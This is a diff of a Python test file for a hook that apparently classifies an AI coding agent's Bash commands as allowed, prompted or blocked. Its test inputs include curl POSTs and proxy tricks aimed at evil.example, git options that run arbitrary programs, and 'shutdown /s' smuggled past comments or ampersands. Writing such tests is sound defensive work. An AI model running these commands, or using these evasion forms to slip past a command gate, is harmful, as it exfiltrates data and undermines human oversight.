@@ -1,6 +1,9 @@
 """Unit tests for the pure parsing/classification helpers - the pieces most
 prone to subtle regression during refactoring."""
 import os
+import re
+import shutil
+import subprocess
 import sys
 import tempfile
 
@@ -12,33 +15,48 @@ sys.path.insert(0, PLUGIN_DIR)
 
 from safe_compounds.shell import (  # noqa: E402
     ASSIGNMENT_ONLY, UNPARSEABLE_SEGMENT, extract_substitutions, first_word,
-    has_unquoted_windows_drive_path, rewrite_for_judging, split_segments, strip_redirections, strip_var_assignment,
+    expand_braces, has_unquoted_windows_drive_path, open_groups, rewrite_for_judging,split_segments, strip_redirections, strip_var_assignment,
 )
-from safe_compounds.approve import is_segment_trusted, runs_unvetted_copy  # noqa: E402
+from safe_compounds.approve import is_checked_folder_assignment, is_segment_trusted, runs_unvetted_copy  # noqa: E402
 from safe_compounds.trust import get_trusted  # noqa: E402
 from safe_compounds import trust  # noqa: E402
 from safe_compounds import config  # noqa: E402
 from safe_compounds.commands import (  # noqa: E402
-    is_git_command_safe, is_curl_safe, is_output_redirection_safe, is_sed_command_safe, is_start_safe,
+    is_curl_safe, is_output_redirection_safe, is_sed_command_safe, is_start_safe,
     is_taskkill_safe, check_cwd_file_command, _curl_has_write_flag,
 )
-from safe_compounds.paths import is_safe_read_location  # noqa: E402
+from safe_compounds.paths import is_safe_read_location, path_under  # noqa: E402
 from safe_compounds import paths  # noqa: E402
+from safe_compounds import commands  # noqa: E402
+from safe_compounds.program_forms import is_program_form_safe  # noqa: E402
 from safe_compounds import writes  # noqa: E402
 from safe_compounds import procs  # noqa: E402
 from safe_compounds.mcp import classify_mcp_tool  # noqa: E402
 from safe_compounds.enforce import (  # noqa: E402
     detect_complex_bash, detect_simple_expansion, detect_cd_compound, detect_function_definition,
-    detect_plugin_cache_reference, detect_claude_jobs_write, detect_global_claude_md_read,detect_gh_api_contents_write, detect_raw_trello_write,
+    detect_plugin_cache_reference, detect_claude_jobs_write, detect_global_claude_md_read, detect_raw_trello_write,
     detect_unbounded_wide_find, detect_tool_results_reference, enforce_bash, detect_positional_expansion,
+    _launched_runs, detect_program_run_as_module, detect_missing_flake8,
 )
-from safe_compounds.scripts import check_node_segment, check_python_segment, get_block_reason, reset_block_reason  # noqa: E402
+from safe_compounds.blocks import find_block  # noqa: E402
+from safe_compounds.scripts import (  # noqa: E402
+    check_node_segment, check_python_segment, get_block_reason, is_env_chdir_safe, is_unread_script_call,
+    reset_block_reason,
+)
 from safe_compounds.shell import bash_words, find_url_with_unquoted_glob  # noqa: E402
 from safe_compounds import ai  # noqa: E402
+from safe_compounds import engine  # noqa: E402
+from safe_compounds import checks  # noqa: E402
 from safe_compounds import curl_judge  # noqa: E402
 from safe_compounds import workflow  # noqa: E402
 from safe_compounds.workflow import classify_workflow_tool  # noqa: E402
 from safe_compounds.worktree_tool import classify_enter_worktree, classify_exit_worktree  # noqa: E402
+
+
+def detect_gh_api_contents_write(command):
+    """True when the block table fires on `command` with the Contents API entry."""
+    found = find_block(_launched_runs(command))
+    return bool(found) and any('contents' in str(rule['path']) for rule in found[0].get('api', []))
 
 
 def set_config(**kwargs):
@@ -150,13 +168,13 @@ class TestRewriteForJudging:
         ("node a.js & node b.js & wait", "node a.js ; node b.js ; wait"),
         ("npm run dev &", "npm run dev ;"),
         ("node a.js 2>&1 &\nwait", "node a.js 2>&1 ;\nwait"),
-        ("ls \\\n& shutdown /s", "ls \\\n; shutdown /s"),
+        ("ls \\\n& shutdown /s", "ls ; shutdown /s"),
         ("ls a\\ #b & shutdown /s", "ls a\\ #b ; shutdown /s"),
         ("ls # it's fine\nshutdown /s", "ls \nshutdown /s"),
         ("ls # x \\\nshutdown /s", "ls \nshutdown /s"),
     ])
     def test_background_ampersands_and_comments(self, cmd, rewritten):
-        assert rewrite_for_judging(cmd) == (rewritten, False)
+        assert rewrite_for_judging(cmd) == (rewritten, False, '&' in cmd)
 
     @pytest.mark.parametrize("cmd", [
         "ls missing 2>&1",
@@ -172,7 +190,7 @@ class TestRewriteForJudging:
         "echo ${HOME} && ls",
     ])
     def test_other_ampersands_and_hashes_are_kept(self, cmd):
-        assert rewrite_for_judging(cmd) == (cmd, False)
+        assert rewrite_for_judging(cmd) == (cmd, False, False)
 
     @pytest.mark.parametrize("cmd", [
         "(ls -a)# it's\nshutdown /s",
@@ -196,6 +214,96 @@ class TestRewriteForJudging:
     ])
     def test_unreadable_hash_or_ampersand_is_unsure(self, cmd):
         assert rewrite_for_judging(cmd)[1] is True
+
+
+class TestAfterAClosedGroup:
+    @pytest.mark.parametrize("cmd, rewritten", [
+        ("(ls) & (pwd) & wait", "ls  ;  pwd  ; wait"),
+        ("( (ls) ) & pwd", "ls     ; pwd"),
+        ("# note\n( (ls) ) & pwd", "\n  ls     ; pwd"),
+    ])
+    def test_ampersand_is_read(self, cmd, rewritten):
+        text, unsure, backgrounded = rewrite_for_judging(cmd)
+        assert (text.split(), unsure, backgrounded) == (rewritten.split(), False, True)
+
+    @pytest.mark.parametrize("cmd", [
+        "(ls & pwd)",
+        "( (ls) & pwd )",
+        "(ls) | (pwd & ls)",
+        "x=$(ls) & pwd",
+        "((1)) & pwd",
+        "a=(b) & pwd",
+        "rm !(keep) & pwd",
+        "(echo ${x}) & pwd",
+        "(echo ${x:-)} & ls",
+        "[[ x =~ (a) ]] & pwd",
+    ])
+    def test_stays_unsure(self, cmd):
+        assert rewrite_for_judging(cmd)[1] is True
+
+    def test_group_jobs_reads_a_group_ampersand(self):
+        text, unsure, backgrounded = rewrite_for_judging("(ls & pwd & wait)", group_jobs=True)
+        assert (text.split(), unsure, backgrounded) == (['ls', ';', 'pwd', ';', 'wait'], False, True)
+        for cmd in ("(echo ${x} & wait)", "x=$(ls & wait)", "{ (ls & wait); }"):
+            assert rewrite_for_judging(cmd, group_jobs=True)[1] is True, cmd
+
+    def test_grouped_fan_out_the_model_approves_is_blocked(self, tmp_path, monkeypatch, capsys):
+        import hook
+        monkeypatch.setenv('CLAUDE_CWD', str(tmp_path))
+        monkeypatch.setattr('safe_compounds.commands.is_unknown_command_safe', lambda *a: True)
+        with pytest.raises(SystemExit):
+            hook.dispatch({'tool_name': 'Bash', 'tool_input': {'command': '(mytool a & mytool b & wait)'}})
+        assert hook.BACKGROUND_JOB_REASON[:40] in capsys.readouterr().out
+
+
+class TestLineContinuations:
+    @pytest.mark.parametrize("cmd, rewritten", [
+        ("echo $\\\n(ls)", "echo $(ls)"),
+        ('echo "a\\\nb"', 'echo "ab"'),
+        ("echo 'a\\\nb'", "echo 'a\\\nb'"),
+        ("echo $'a\\\nb'", "echo $'a\\\nb'"),
+        ("ls # a\\\npwd", "ls \npwd"),
+        ("ls &\\\n& pwd", "ls && pwd"),
+    ])
+    def test_dropped_where_bash_drops_them(self, cmd, rewritten):
+        assert rewrite_for_judging(cmd)[0] == rewritten
+
+
+class TestOpenGroups:
+    @pytest.mark.parametrize("cmd, opened", [
+        ("(ls && pwd)", "ls && pwd"),
+        ("a || (b; c) 2>&1 | d", "a ||  b; c  2>&1 | d"),
+        ("! (ls)", "!  ls"),
+        ("ls |& (grep x)", "ls |&  grep x"),
+        ("if ! (ls); then pwd; fi", "if !  ls ; then pwd; fi"),
+        ("( (ls) )", "ls"),
+        ("(echo ')')", "echo ')'"),
+    ])
+    def test_groups_are_opened(self, cmd, opened):
+        assert open_groups(cmd) == opened
+
+    @pytest.mark.parametrize("cmd", [
+        "(python; true) < s.py",
+        "cat <\\\n(ls)",
+        "( (ls); true ) < s.py",
+        "(ls) > out.txt",
+        "(ls) >/dev/nullx",
+        "(ls) <<< x",
+        "((i++))",
+        "echo $(ls)",
+        "diff <(ls) b",
+        "a=(x y)",
+        "rm -f !(keep)",
+        "rm -f \\\n!(keep)",
+        "rm \\; !(keep)",
+        "rm !\\\n(keep)",
+        "f() (ls)",
+        "case x in a) ls;; esac",
+        "(ls",
+        "find . '(' -name x ')'",
+    ])
+    def test_other_parentheses_stay(self, cmd):
+        assert open_groups(cmd) == cmd
 
 
 class TestAnsiQuoting:
@@ -259,7 +367,7 @@ class TestFirstWord:
 
 class TestProgramByPath:
     """A program spelled out by path is approved from an admin-only folder or
-    .tmp/ (runs_unvetted_copy)."""
+    a trusted location (runs_unvetted_copy)."""
 
     @pytest.mark.parametrize('seg', [
         'ls -la',
@@ -271,7 +379,7 @@ class TestProgramByPath:
         'then /usr/bin/ls',
         'if git status',
         'export FOO=1',
-        '"git" status it\'s',
+        '"grep" status it\'s',
         '"/c/Program Files/Git/usr/bin/ls.exe" it\'s',
         'time git status',
     ])
@@ -283,7 +391,6 @@ class TestProgramByPath:
         '"/c/Users/someone/Downloads/any folder/git.exe" status',
         'C:/Users/someone/AppData/Local/Temp/x/ls.exe',
         '~/bin/ls',
-        './ls',
         '../../.tmp/tofu/tofu version',
         '/usr/local/bin/ls',
         '"/c/Program Files/../Users/someone/Downloads/ls.exe"',
@@ -294,7 +401,6 @@ class TestProgramByPath:
         '/usr/bin/{../../home/someone/x,.}/ls -la',
         '/home/someone/link/../../../usr/bin/ls',
         '//usr/bin/ls',
-        'then ./ls',
         'if /c/Users/someone/ls',
         'then git push --force',
         'PATH=/c/Users/someone/Downloads git status',
@@ -318,8 +424,12 @@ class TestProgramByPath:
         'timeout 600 .tmp/go-dl/go/bin/go vet ./...',
         'then .tmp/mytool',
         '.tmp/tofu/tofu version',
+        # The tests run from inside this repo, a trusted location.
+        './ls',
+        'then ./ls',
+        'sub/.tmp/mytool',
     ])
-    def test_program_in_tmp_approved(self, seg):
+    def test_program_in_trusted_location_approved(self, seg):
         assert is_segment_trusted(seg, get_trusted())
 
     @pytest.mark.parametrize('seg', [
@@ -327,7 +437,6 @@ class TestProgramByPath:
         '.tmp/*/mytool',
         '.tmp/{a,b}/mytool',
         '$HOME/.tmp/mytool',
-        'sub/.tmp/mytool',
         '.tmp/tofu/tofu apply',
         '.tmp/bin/bash -c ls',
         '.tmp/x/run.bat',
@@ -387,103 +496,301 @@ class TestExtractSubstitutions:
         assert extract_substitutions("echo '$(date)'") == []
 
 
-class TestGit:
-    # allowlist: known read-only / reversible subcommands pass
-    def test_status_ok(self):
-        assert is_git_command_safe("git status") is True
+def git_decision(command, alone=True):
+    """The shape engine's decision for one git call: allow, prompt, block or
+    fallback."""
+    return engine.judge(engine.segment_words(strip_redirections(command)), alone=alone).decision
 
-    def test_commit_ok(self):
-        assert is_git_command_safe("git commit -m x") is True
 
-    def test_push_plain_ok(self):
-        assert is_git_command_safe("git push") is True
+class TestGitEngine:
+    """git as specs/git.json and the shape engine (engine.py) judge it."""
 
-    def test_reset_soft_ok(self):
-        assert is_git_command_safe("git reset --soft HEAD~1") is True
+    @pytest.mark.parametrize("cmd", [
+        "git status", "git commit -m x", "git commit -am x", "git push", "git reset --soft HEAD~1",
+        "git checkout -b feature", "git clean -n", "git branch -D old", "git rebase main",
+        "git -C .tmp/repo sparse-checkout set board/meeting", "git log -5 --oneline", "git",
+        "git --version", "git -C dir", "git -C dir 2>/dev/null", "git status 2>/dev/null",
+        "git reset --hard origin/main", "git -c core.pager=cat log", "git config user.name 'A B'",
+        "git config --get core.pager", "git stash show -p", "git worktree list",
+    ])
+    def test_allowed(self, cmd):
+        assert git_decision(cmd) == 'allow', cmd
 
-    def test_checkout_branch_ok(self):
-        assert is_git_command_safe("git checkout -b feature") is True
+    @pytest.mark.parametrize("cmd", [
+        "git reset --hard HEAD~2","git reset --hard origin/main -- x", "git -C /etc/other checkout .",
+        "git checkout -f main", "git push --mirror origin", "git push --prune origin",
+        "git tag -d v1", "git switch -f main",
+    ])
+    def test_role_prompts(self, cmd):
+        assert git_decision(cmd) in ('prompt', 'fallback'), cmd
 
-    def test_clean_dry_ok(self):
-        assert is_git_command_safe("git clean -n") is True
+    @pytest.mark.parametrize("cmd", [
+        "git rebase -x 'echo hi' main", "git rebase --exec='echo hi' main", "git grep -Oecho foo",
+        "git grep --open-files-in-pager=echo foo", "git bisect run echo hi", "git push --receive-pack=x origin",
+        "git fetch --upload-pack=x", "git clone -u x https://example.com/r.git", "git archive --exec=x HEAD",
+        "git --exec-path=.tmp status", "git merge -s evil main",
+    ])
+    def test_runs_program_prompts(self, cmd):
+        assert git_decision(cmd) in ('prompt', 'fallback'), cmd
 
-    # destructive flags / unlisted subcommands fall through
-    def test_push_force_blocked(self):
-        assert is_git_command_safe("git push --force") is False
+    @pytest.mark.parametrize("cmd", [
+        "git config core.pager 'echo hi'", "git config alias.zz '!echo hi'", "git config core.hooksPath .tmp",
+        "git -c core.sshCommand='echo hi' remote update", "git -c core.fsmonitor=x status",
+        "git -c diff.external=x diff", "git clone -c core.hooksPath=x https://example.com/r.git",
+        "git config set core.pager less-evil", "git config --unset alias.x",
+    ])
+    def test_config_keys_outside_the_allowlist_prompt(self, cmd):
+        assert git_decision(cmd) == 'prompt', cmd
 
-    def test_push_force_variants_not_safe(self):
-        for cmd in ("git push -f", "git push --force-with-lease", "git push -uf origin x",
-                    "git push origin +x", "git push --force-if-includes"):
-            assert is_git_command_safe(cmd) is False, cmd
+    @pytest.mark.parametrize("cmd", [
+        "git push -o ad origin main", "git push -oad origin main",
+        "git clone -b cu https://example.com/r.git .tmp/r", "git clone --branch=uc https://example.com/r.git",
+    ])
+    def test_option_values_are_not_read_as_options(self, cmd):
+        assert git_decision(cmd) == 'allow', cmd
 
-    def test_push_delete_needs_local_unprotected_branch(self, monkeypatch):
-        from safe_compounds import commands
-        monkeypatch.setattr(commands, "_git_default_branch", lambda: "trunky")
-        local = {"feat"}
-        monkeypatch.setattr(commands, "_git_ref_succeeds",
-                            lambda *a: a[-1].removeprefix("refs/heads/") in local | {"main", "trunky"})
-        assert is_git_command_safe("git push origin --delete feat") is True
-        assert is_git_command_safe("git push origin -d feat") is True
-        assert is_git_command_safe("git push origin :feat") is True
-        assert is_git_command_safe("git push origin --delete gone") is False
-        assert is_git_command_safe("git push origin --delete main") is False
-        assert is_git_command_safe("git push origin :main") is False
-        assert is_git_command_safe("git push origin --delete trunky") is False
-        assert is_git_command_safe("git push origin --delete feat gone") is False
-        assert is_git_command_safe("git push --delete origin") is False
+    @pytest.mark.parametrize("cmd, spelling", [
+        ("git push --recei=x origin main", "--receive-pack"), ("git push origin :old", "--delete old"),
+        ("git -C {.,clean} -n status", "Write each word out"), ("git push --force-w", "--force-with-lease"),
+    ])
+    def test_standard_spelling_blocks(self, cmd, spelling):
+        verdict = engine.judge(engine.segment_words(cmd))
+        assert verdict.decision == 'block' and spelling in verdict.reason, cmd
 
-    def test_force_push_blocked_with_new_commit_message(self):
-        reason = enforce_bash("git -C /repo push --force origin x")
-        assert reason and "new commit" in reason
+    def test_a_value_that_looks_like_an_option_is_read_as_one_too(self):
+        assert git_decision("git log --author --output=/etc/x") == 'prompt'
+
+    @pytest.mark.parametrize("cmd", [
+        "git push -f", "git push --force-with-lease", "git push -uf origin x", "git push origin +x",
+        "git push --force-if-includes", "git -C /repo push --force",
+    ])
+    def test_force_push_blocks(self, cmd):
+        reason = enforce_bash(cmd)
+        assert reason and "new commit" in reason, cmd
+
+    def test_force_push_block_leaves_plain_pushes(self):
         assert enforce_bash("git push origin feature") is None
         assert enforce_bash("git push origin --delete feature") is None
 
     def test_worktree_force_remove_blocked_with_finish_the_merge_message(self):
         for cmd in ("git worktree remove --force /w", "git worktree remove -f /w",
-                    "git -C /repo worktree remove /w --force", "git worktree remove -ff /w",
-                    "git worktree remove --forc /w"):
+                    "git -C /repo worktree remove /w --force", "git worktree remove -ff /w"):
             reason = enforce_bash(cmd)
             assert reason and "finish the merge" in reason, cmd
+        assert "`--force` in full" in enforce_bash("git worktree remove --forc /w")
         assert enforce_bash("git worktree remove /w") is None
         assert enforce_bash("git worktree add -f /w branch") is None
         assert enforce_bash("git worktree list") is None
 
-    def test_reset_hard_blocked(self):
-        assert is_git_command_safe("git reset --hard") is False
+    def test_git_gh_blocks(self):
+        assert "not a git command" in enforce_bash("git gh pr list")
 
-    def test_checkout_dot_allowed(self):
-        assert is_git_command_safe("git checkout .") is True
+    def test_live_check_runs_alone(self):
+        reason = enforce_bash("git branch -D x && git push origin --delete x")
+        assert reason and "own command" in reason
+        assert "own command" in enforce_bash("timeout 5 git push origin --delete x")
 
-    def test_branch_delete_allowed(self):
-        assert is_git_command_safe("git branch -D old") is True
-
-    def test_clean_force_blocked(self):
-        assert is_git_command_safe("git clean -fd") is False
-
-    def test_rebase_allowed(self):
-        assert is_git_command_safe("git rebase main") is True
-
-    def test_sparse_checkout_allowed(self):
-        assert is_git_command_safe("git -C .tmp/repo sparse-checkout set board/meeting") is True
-
-    def test_global_opt_before_subcommand(self):
-        assert is_git_command_safe("git -C /repo push --force") is False
-
-    def test_redirect_not_mistaken_for_subcommand(self):
-        # A redirect after global opts must not be read as the subcommand;
-        # a subcommand-less git invocation is harmless (allow_empty).
-        assert is_git_command_safe("git -C dir 2>/dev/null") is True
-        assert is_git_command_safe("git -C dir 2> /dev/null") is True
-        assert is_git_command_safe("git status 2>/dev/null") is True
-
-    # "git -C <dir>" is not a special form to block: its safety is decided by the
-    # subcommand + flags exactly as without -C. enforce_bash must let it through so
-    # the subcommand checker can validate it (the shell CWD resets between Bash
-    # calls, so "cd <dir> && git ..." is not a usable alternative).
     def test_global_opt_not_blocked_by_enforce(self):
         assert enforce_bash("git -C /repo push -u origin feature") is None
         assert enforce_bash("git -C /repo add file.txt") is None
         assert enforce_bash("git -C /repo commit -m x") is None
+
+    def test_outputs_land_where_a_command_may_write(self, tmp_path, monkeypatch):
+        monkeypatch.setenv('CLAUDE_CWD', str(tmp_path))
+        assert git_decision("git diff --output=.tmp/x.diff") == 'allow'
+        assert git_decision("git format-patch -o out -1") == 'allow'
+        assert git_decision("git -c format.outputDirectory=out format-patch -1") == 'allow'
+        for cmd in ("git diff --output=/etc/x", "git format-patch -o ~/Documents -1",
+                    "git -c format.outputDirectory=~/Documents format-patch -1", "git archive -o /etc/a.zip HEAD",
+                    "git read-tree --index-output=/etc/i HEAD", "git --work-tree=/etc checkout main"):
+            assert git_decision(cmd) == 'prompt', cmd
+
+    def test_new_repos_sit_in_a_trusted_place(self, tmp_path, monkeypatch):
+        monkeypatch.setenv('CLAUDE_CWD', str(tmp_path))
+        assert git_decision("git init sub") == 'allow'
+        assert git_decision("git clone https://example.com/r.git") == 'allow'
+        for cmd in ("git init ~/elsewhere", "git clone https://example.com/r.git ~/r",
+                    "git init --template=t sub", "git init --separate-git-dir=.tmp/g sub"):
+            assert git_decision(cmd) == 'prompt', cmd
+
+    @pytest.mark.parametrize('command', [
+        "git clone -q https://github.com/octo-example/widgets.git ~/Dev/octo-example/widgets",
+        "git clone https://github.com/Octo-Example/Widgets/ ~/Dev/octo-example/widgets",
+        "git clone git@github.com:octo-example/widgets.git ~/Dev/octo-example/widgets",
+        "git clone ssh://git@github.com/octo-example/.github ~/Dev/octo-example/.github",
+        "git -C ~/Dev clone https://github.com/octo-example/widgets octo-example/widgets",
+    ])
+    def test_clone_into_the_repos_dev_checkout(self, tmp_path, monkeypatch, command):
+        monkeypatch.setenv('CLAUDE_CWD', str(tmp_path))
+        assert git_decision(command) == 'allow'
+
+    @pytest.mark.parametrize('command', [
+        "git clone https://github.com/octo-example/widgets ~/Dev/widgets",
+        "git clone https://github.com/octo-example/widgets ~/Dev/other/widgets",
+        "git clone https://github.com/octo-example/widgets ~/Dev/octo-example/other",
+        "git clone https://github.com/octo-example/widgets ~/Dev/octo-example/widgets/deeper",
+        "git clone https://example.com/octo-example/widgets ~/Dev/octo-example/widgets",
+        "git clone https://github.com/octo-example/.. ~/Dev/octo-example/..",
+        "git clone -c core.hooksPath=h https://github.com/octo-example/widgets ~/Dev/octo-example/widgets",
+        "git clone -u x https://github.com/octo-example/widgets ~/Dev/octo-example/widgets",
+        "git init ~/Dev/octo-example/widgets",
+        "git -C ~/Dev/octo-example/widgets clone https://github.com/octo-example/widgets",
+        "git -C ~/Documents clone",
+    ])
+    def test_other_clones_into_dev_prompt(self, tmp_path, monkeypatch, command):
+        monkeypatch.setenv('CLAUDE_CWD', str(tmp_path))
+        assert git_decision(command) == 'prompt'
+
+    def test_a_dev_checkout_that_links_elsewhere_does_not_count(self, tmp_path, monkeypatch):
+        home = tmp_path / 'home'
+        (home / 'Dev' / 'o').mkdir(parents=True)
+        (tmp_path / 'elsewhere').mkdir()
+        monkeypatch.setenv('HOME', str(home))
+        monkeypatch.setenv('USERPROFILE', str(home))
+        url = 'https://github.com/o/r'
+        assert paths.is_dev_checkout('~/Dev/o/r', url)
+        _link(tmp_path / 'elsewhere', home / 'Dev' / 'o' / 'r')
+        assert not paths.is_dev_checkout('~/Dev/o/r', url)
+
+    @pytest.mark.parametrize('command', [
+        "gh repo clone octo-example/widgets ~/Dev/octo-example/widgets",
+        "gh repo clone https://github.com/octo-example/widgets ~/Dev/octo-example/widgets",
+        "gh repo clone octo-example/widgets .tmp/w",
+        "gh repo clone octo-example/widgets",
+        "gh repo clone widgets",
+        "gh repo clone --help",
+    ])
+    def test_gh_clone_passes_as_its_git_clone(self, tmp_path, monkeypatch, command):
+        monkeypatch.setenv('CLAUDE_CWD', str(tmp_path))
+        assert commands.is_gh_command_safe(command)
+
+    @pytest.mark.parametrize('command', [
+        "gh repo clone octo-example/widgets ~/Documents/widgets",
+        "gh repo clone octo-example/widgets ~/Dev/octo-example/widgets -- -q",
+        "gh repo clone -u origin octo-example/widgets .tmp/w -- --depth 1",
+        "gh repo clone octo-example/widgets ~/Documents/widgets --help=false",
+        "gh repo clone octo-example/widgets ~/Documents/widgets -h=false",
+        "gh repo clone octo-example/widgets -u -- -- -c core.sshCommand=x",
+        "gh repo clone octo-example/widgets .tmp/w -- --config core.hooksPath=h",
+        "gh repo clone octo-example/widgets .tmp/w -- -u x",
+        "gh repo clone octo-example/widgets .tmp/w -- --template=t",
+        "gh repo clone widgets ~/Dev/octo-example/widgets",
+        "gh repo clone octo-example/widgets -- ~/Documents/widgets",
+        "gh repo clone -u -h octo-example/widgets ~/Documents/widgets",
+    ])
+    def test_gh_clone_prompts_without_asking_the_judge(self, tmp_path, monkeypatch, command):
+        monkeypatch.setenv('CLAUDE_CWD', str(tmp_path))
+        monkeypatch.setattr(commands, 'judge_command', lambda *args: True)
+        assert not commands.is_gh_command_safe(command)
+
+    def test_apply_outside_a_work_tree_needs_a_report_option(self, tmp_path, monkeypatch):
+        monkeypatch.setenv('CLAUDE_CWD', str(tmp_path))
+        assert git_decision("git apply --check p.diff") == 'allow'
+        for cmd in ("git apply p.diff", "git apply --check --apply p.diff", "git apply --stat --no-stat p.diff",
+                    "git apply --check --build-fake-ancestor=/etc/x p.diff"):
+            assert git_decision(cmd) != 'allow', cmd
+
+    def test_apply_in_a_work_tree_needs_no_report_option(self, tmp_path, monkeypatch):
+        (tmp_path / '.git').mkdir()
+        (tmp_path / '.git' / 'HEAD').write_text('ref: refs/heads/main\n')
+        monkeypatch.setenv('CLAUDE_CWD', str(tmp_path))
+        assert git_decision("git apply p.diff") == 'allow'
+        for cmd in ("git apply --unsafe-paths p.diff", "git apply --build-fake-ancestor=/etc/x p.diff"):
+            assert git_decision(cmd) != 'allow', cmd
+
+    def test_a_remote_is_listed_once_per_call_with_the_longer_limit(self, monkeypatch):
+        import hook
+        listings = []
+
+        def read(folder, *git_args, timeout=10):
+            if git_args[0] == 'ls-remote':
+                listings.append(timeout)
+                return None
+            return 'https://example.com/r.git\n'
+
+        monkeypatch.setattr(checks, '_git_read', read)
+        checks._remote_refs.cache_clear()
+        assert checks._remote_refs('repo', 'origin') is None
+        assert checks._remote_refs('repo', 'origin') is None
+        assert listings == [checks.LISTING_TIMEOUT]
+        hook.reset_state({})
+        checks._remote_refs('repo', 'origin')
+        assert len(listings) == 2
+        checks._remote_refs.cache_clear()
+
+    def test_push_delete_needs_commits_held_locally_or_on_main(self, tmp_path, monkeypatch):
+        def git(repo, *args):
+            subprocess.run(["git", "-C", str(repo), "-c", "user.name=t", "-c", "user.email=t@example.com",
+                            *args], check=True, capture_output=True)
+
+        def commit_on(branch):
+            git(work, "checkout", "-q", "-b", branch, "trunky")
+            git(work, "commit", "-q", "--allow-empty", "-m", branch)
+            git(work, "push", "-q", "origin", branch)
+            git(work, "checkout", "-q", "trunky")
+
+        origin, work, other = tmp_path / "origin.git", tmp_path / "work", tmp_path / "other"
+        subprocess.run(["git", "init", "-q", "--bare", "-b", "trunky", str(origin)], check=True)
+        subprocess.run(["git", "init", "-q", "-b", "trunky", str(work)], check=True)
+        git(work, "commit", "-q", "--allow-empty", "-m", "start")
+        git(work, "remote", "add", "origin", str(origin))
+        git(work, "push", "-q", "origin", "trunky", "trunky:merged", "trunky:main")
+        for branch in ("kept", "renamed", "behind", "gone", "remote-only"):
+            commit_on(branch)
+        git(work, "branch", "-m", "renamed", "another-name")
+        git(work, "branch", "-f", "behind", "trunky")
+        git(work, "branch", "-D", "gone")
+        git(work, "push", "-q", "origin", "remote-only:second-copy")
+        git(work, "branch", "-D", "remote-only")
+        # `landed` is on the remote's default branch and in no local branch.
+        commit_on("landed")
+        git(work, "push", "-q", "origin", "landed:trunky")
+        git(work, "branch", "-D", "landed")
+        # `closed-pr` is in no local branch, but a pull request's head ref on the remote holds its tip.
+        commit_on("closed-pr")
+        git(work, "push", "-q", "origin", "closed-pr:refs/pull/7/head")
+        git(work, "branch", "-D", "closed-pr")
+        git(work, "config", "user.email", "t@example.com")
+        # `teammate` was pushed from this clone but its commit has another author.
+        git(work, "checkout", "-q", "-b", "teammate", "trunky")
+        git(work, "-c", "user.email=o@example.com", "commit", "-q", "--allow-empty", "--author=O <o@example.com>",
+            "-m", "teammate")
+        git(work, "push", "-q", "origin", "teammate")
+        git(work, "checkout", "-q", "trunky")
+        git(work, "branch", "-D", "teammate")
+        subprocess.run(["git", "clone", "-q", str(origin), str(other)], check=True)
+        # `fetched` has the user's email but was pushed from another clone and only fetched here.
+        git(other, "checkout", "-q", "-b", "fetched", "origin/trunky")
+        git(other, "commit", "-q", "--allow-empty", "-m", "fetched")
+        git(other, "push", "-q", "origin", "fetched")
+        git(work, "fetch", "-q", "origin")
+        # The check reads the folder the command runs in, not the hook's own.
+        monkeypatch.setenv('CLAUDE_CWD', str(work))
+        monkeypatch.chdir(tmp_path)
+
+        for cmd in ("git push origin --delete kept", "git push origin -d kept renamed merged",
+                    "git push -q origin --delete refs/heads/merged", "git push origin --delete landed",
+                    "git push origin --delete closed-pr"):
+            assert git_decision(cmd) == 'allow', cmd
+        # Your own pushed work passes although no local branch holds it (`gone` was deleted,
+        # `behind` was reset, `remote-only` pushed under another name).
+        for cmd in ("git push origin --delete behind", "git push origin --delete gone",
+                    "git push origin --delete remote-only", "git push origin --delete kept gone"):
+            assert git_decision(cmd) == 'allow', cmd
+        for cmd in ("git push origin --delete teammate", "git push origin --delete fetched",
+                    "git push origin --delete kept fetched",
+                    "git push origin --delete no-such-branch", "git push origin --delete main",
+                    "git push --delete origin", "git push elsewhere --delete kept",
+                    "git push -qd origin teammate", "git -c a.b=c push origin --delete kept"):
+            assert git_decision(cmd) == 'prompt', cmd
+        assert git_decision("git push origin :kept") == 'block'
+        assert git_decision("git push origin --delete kept", alone=False) == 'block'
+
+        # -C decides which repo holds the commits: the clone has no local `kept`.
+        assert git_decision(f"git -C '{other.as_posix()}' push origin --delete kept") == 'prompt'
+        monkeypatch.setenv('CLAUDE_CWD', str(other))
+        assert git_decision(f"git -C '{work.as_posix()}' push origin --delete kept") == 'allow'
+        assert git_decision("git -C ../work push origin --delete kept") == 'allow'
 
 
 class TestCurl:
@@ -508,6 +815,44 @@ class TestCurl:
         set_config(curl_domains=["mycorp.example"])
         monkeypatch.setenv("SAFE_COMPOUNDS_DISABLE_AI", "1")
         assert is_curl_safe('curl -X POST https://other.com/x') is False
+
+    @pytest.mark.parametrize("cmd", [
+        'curl -s -X PUT "localhost:9231/json/new?about:blank"',
+        "curl -XDELETE 127.0.0.1:3000/items/1",
+        "curl -sS -m 5 -H 'Content-Type: application/json' -d '{\"a\":1}' http://localhost:3000/x",
+        "curl --request POST --url http://localhost/x -o .tmp/out.json",
+        "curl -X POST mycorp.example/x",
+        "curl -X POST https://API.MyCorp.example:443/x -d see=https://evil.example",
+    ])
+    def test_write_to_trusted_targets(self, cmd, monkeypatch):
+        set_config(curl_domains=["mycorp.example"])
+        monkeypatch.setenv("SAFE_COMPOUNDS_DISABLE_AI", "1")
+        assert is_curl_safe(cmd) is True
+
+    @pytest.mark.parametrize("cmd", [
+        'curl -X POST https://evil.example/api -d "see http://localhost/"',
+        "curl -X POST https://evil.example -H 'Referer: http://localhost/'",
+        "curl -X DELETE http://localhost:1/x https://evil.example/1",
+        "curl -X DELETE http://localhost:1/x evil.example",
+        "curl -X DELETE http://localhost/ --url https://evil.example/1",
+        "curl -X DELETE --head https://evil.example http://localhost/",
+        "curl -X POST http://localhost@evil.example/ -d a=1",
+        "curl -X POST https://mycorp.example.evil.example/x",
+        "curl -X POST https://notmycorp.example/x",
+        "curl -X POST ftp://localhost/x",
+        "curl -X POST http://{localhost,evil.example}/",
+        "curl -X POST http://localhost/ -d {a,https://evil.example}",
+        "curl -X POST http://localhost/ -x http://evil.example:8 -d a=1",
+        "curl -X POST http://localhost/ --proxy http://evil.example:8",
+        "curl -X POST http://localhost/ --connect-to localhost:80:evil.example:80",
+        "curl -X POST http://localhost/ -K cfg",
+        "curl -X POST http://localhost/ --next https://evil.example/",
+        "curl -X POST",
+    ])
+    def test_write_reaching_elsewhere(self, cmd, monkeypatch):
+        set_config(curl_domains=["mycorp.example"])
+        monkeypatch.setenv("SAFE_COMPOUNDS_DISABLE_AI", "1")
+        assert is_curl_safe(cmd) is False
 
 
 class TestCurlAiJudge:
